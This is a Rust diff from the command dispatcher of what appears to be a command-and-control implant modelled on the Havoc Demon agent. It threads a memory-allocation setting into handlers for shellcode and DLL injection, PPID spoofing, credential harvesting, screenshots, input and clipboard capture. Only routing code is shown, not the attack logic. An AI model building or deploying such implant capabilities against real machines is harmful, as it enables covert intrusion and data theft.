@@ -286,13 +286,19 @@ pub fn dispatch_with_transport(
     match cmd {
         DemonCommand::CommandNoJob | DemonCommand::CommandGetJob => DispatchResult::Ignore,
         DemonCommand::CommandSleep => handle_sleep(&package.payload, config),
-        DemonCommand::CommandFs => {
-            filesystem::handle_fs(&package.payload, package.request_id, downloads, mem_files)
-        }
+        DemonCommand::CommandFs => filesystem::handle_fs(
+            &package.payload,
+            package.request_id,
+            downloads,
+            mem_files,
+            config.memory_alloc,
+        ),
         DemonCommand::CommandTransfer => transfer::handle_transfer(&package.payload, downloads),
-        DemonCommand::CommandProc => process::handle_proc(&package.payload, package.request_id),
+        DemonCommand::CommandProc => {
+            process::handle_proc(&package.payload, package.request_id, config.memory_alloc)
+        }
         DemonCommand::CommandProcList => {
-            process::handle_proc_list(&package.payload, package.request_id)
+            process::handle_proc_list(&package.payload, package.request_id, config.memory_alloc)
         }
         DemonCommand::CommandNet => network_entry::handle_net(&package.payload),
         DemonCommand::CommandToken => token_entry::handle_token(&package.payload, token_vault),
@@ -303,10 +309,10 @@ pub fn dispatch_with_transport(
             inject::handle_inject_shellcode(&package.payload, package.request_id, config)
         }
         DemonCommand::CommandInjectDll => {
-            inject::handle_inject_dll(&package.payload, package.request_id)
+            inject::handle_inject_dll(&package.payload, package.request_id, config.memory_alloc)
         }
         DemonCommand::CommandSpawnDll => {
-            inject::handle_spawn_dll(&package.payload, package.request_id)
+            inject::handle_spawn_dll(&package.payload, package.request_id, config.memory_alloc)
         }
         DemonCommand::CommandProcPpidSpoof => {
             inject::handle_proc_ppid_spoof(&package.payload, config)
@@ -337,12 +343,14 @@ pub fn dispatch_with_transport(
             }
         }
         DemonCommand::CommandHarvest => {
-            harvest::handle_harvest(&package.payload, package.request_id)
+            harvest::handle_harvest(&package.payload, package.request_id, config.memory_alloc)
         }
-        DemonCommand::CommandScreenshot => screenshot::handle_screenshot(package.request_id),
-        DemonCommand::CommandInput => input::handle_input(&package.payload),
+        DemonCommand::CommandScreenshot => {
+            screenshot::handle_screenshot(package.request_id, config.memory_alloc)
+        }
+        DemonCommand::CommandInput => input::handle_input(&package.payload, config.memory_alloc),
         DemonCommand::CommandClipboard => {
-            clipboard::handle_clipboard(&package.payload, package.request_id)
+            clipboard::handle_clipboard(&package.payload, package.request_id, config.memory_alloc)
         }
         DemonCommand::CommandPackageDropped => filesystem::handle_package_dropped(
             &package.payload,
